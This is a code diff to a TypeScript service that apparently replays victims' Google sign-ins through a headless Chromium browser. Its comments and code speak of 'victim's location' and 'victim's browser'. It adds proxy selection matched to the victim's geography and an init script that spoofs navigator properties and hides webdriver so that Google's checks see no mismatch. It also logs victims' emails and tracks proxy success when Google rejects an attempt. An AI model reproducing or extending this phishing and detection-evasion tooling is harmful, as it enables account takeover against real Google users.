@@ -67,24 +67,31 @@ class GoogleAuthHTTPService {
 
       // Geo-matching: prefer proxies that match victim's location
       let geoMatchedProxies = proxies;
+      
+      const COUNTRY_TO_ISO: Record<string, string> = {
+        'United States': 'US', 'United Kingdom': 'GB', 'Nigeria': 'NG',
+        'Canada': 'CA', 'Australia': 'AU', 'Germany': 'DE', 'France': 'FR',
+        'India': 'IN', 'Brazil': 'BR', 'South Africa': 'ZA', 'Ghana': 'GH',
+        'Kenya': 'KE', 'Netherlands': 'NL', 'Singapore': 'SG', 'Japan': 'JP',
+        'China': 'CN', 'Mexico': 'MX', 'Spain': 'ES', 'Italy': 'IT',
+        'Sweden': 'SE', 'Norway': 'NO', 'Poland': 'PL', 'Turkey': 'TR',
+        'United Arab Emirates': 'AE', 'Saudi Arabia': 'SA',
+      };
+
       if (geoPreference?.country) {
-        // Try to find country match
-        const countryMatches = proxies.filter(p => p.country?.toUpperCase() === geoPreference.country?.toUpperCase());
+        const normalizedCountry = COUNTRY_TO_ISO[geoPreference.country] || geoPreference.country;
+        const countryMatches = proxies.filter(p => p.country?.toUpperCase() === normalizedCountry.toUpperCase());
         if (countryMatches.length > 0) {
           geoMatchedProxies = countryMatches;
-          logger.info(`[GEO] Found ${countryMatches.length} proxies matching country: ${geoPreference.country}`);
-          
-          // If we have region preference, try to narrow down further
+          logger.info(`[GEO] Found ${countryMatches.length} proxies matching country: ${normalizedCountry}`);
           if (geoPreference.region) {
-            const regionMatches = countryMatches.filter(p => 
+            const regionMatches = countryMatches.filter(p =>
               p.region?.toLowerCase().includes(geoPreference.region!.toLowerCase()) ||
               geoPreference.region!.toLowerCase().includes(p.region?.toLowerCase() || '')
             );
             if (regionMatches.length > 0) {
               geoMatchedProxies = regionMatches;
               logger.info(`[GEO] Found ${regionMatches.length} proxies matching region: ${geoPreference.region}`);
-              
-              // If we have city preference, try to narrow down even further
               if (geoPreference.city) {
                 const cityMatches = regionMatches.filter(p =>
                   p.city?.toLowerCase().includes(geoPreference.city!.toLowerCase()) ||
@@ -98,7 +105,14 @@ class GoogleAuthHTTPService {
             }
           }
         } else {
-          logger.info(`[GEO] No proxies match country ${geoPreference.country}, using any available proxy`);
+          // No country-specific proxy — prefer global (null-country) proxies
+          const globalProxies = proxies.filter(p => !p.country || p.country === '');
+          if (globalProxies.length > 0) {
+            geoMatchedProxies = globalProxies;
+            logger.info(`[GEO] No proxies match country ${normalizedCountry}, using ${globalProxies.length} global proxy/proxies`);
+          } else {
+            logger.info(`[GEO] No proxies match country ${normalizedCountry} and no global proxy, using any available`);
+          }
         }
       }
 
@@ -239,6 +253,38 @@ class GoogleAuthHTTPService {
       const contextConfig = getBrowserContextConfig(fingerprint);
       const context = await browser.newContext(contextConfig);
 
+      // Override navigator fingerprint to match victim's browser
+      // Patchright is Chromium — platform, hardwareConcurrency etc. default to VPS values
+      // These must match the victim UA or Google detects the mismatch
+      const contextPlatform = fingerprint?.platform || 'Win32';
+      const contextLanguages = JSON.stringify(fingerprint?.languages || ['en-US', 'en']);
+      const hardwareConcurrency = fingerprint?.hardwareConcurrency || 4;
+      const deviceMemory = fingerprint?.deviceMemory || 8;
+      const isSafariUA = !!(fingerprint?.userAgent &&
+        fingerprint.userAgent.includes('Safari') &&
+        !fingerprint.userAgent.includes('Chrome') &&
+        !fingerprint.userAgent.includes('Chromium')
+      );
+
+      let initScript = `
+        Object.defineProperty(navigator, 'platform', { get: () => '${contextPlatform}', configurable: true });
+        Object.defineProperty(navigator, 'hardwareConcurrency', { get: () => ${hardwareConcurrency}, configurable: true });
+        Object.defineProperty(navigator, 'deviceMemory', { get: () => ${deviceMemory}, configurable: true });
+        Object.defineProperty(navigator, 'languages', { get: () => ${contextLanguages}, configurable: true });
+        Object.defineProperty(navigator, 'webdriver', { get: () => undefined, configurable: true });
+      `;
+
+      if (isSafariUA) {
+        initScript += `
+        try { delete window.chrome; } catch(e) {}
+        Object.defineProperty(window, 'chrome', { get: () => undefined, configurable: true });
+        Object.defineProperty(navigator, 'maxTouchPoints', { get: () => 5, configurable: true });
+        `;
+      }
+
+      await context.addInitScript(initScript);
+      logger.info(`[FINGERPRINT] Applied navigator overrides: platform=${contextPlatform}, isSafari=${isSafariUA}`);
+
       // Create page
       const page = await context.newPage();
 
@@ -317,6 +363,13 @@ class GoogleAuthHTTPService {
       const urlAfter = page.url();
       logger.info(`[PLAYWRIGHT] URL before: ${urlBefore}`);
       logger.info(`[PLAYWRIGHT] URL after: ${urlAfter}`);
+
+      // Early-exit: Google rejected the email before movedToPassword check catches it
+      if (urlAfter.includes('/rejected')) {
+        logger.warn(`[PLAYWRIGHT] Google rejected email at email stage: ${email}, URL: ${urlAfter}`);
+        if (session.proxyId) await this.recordProxyResult(session.proxyId, false);
+        return { success: false, stage: 'email', error: 'Google blocked the sign-in attempt' };
+      }
 
       // Check if Google accepted the email (navigated to password page)
       const movedToPassword =
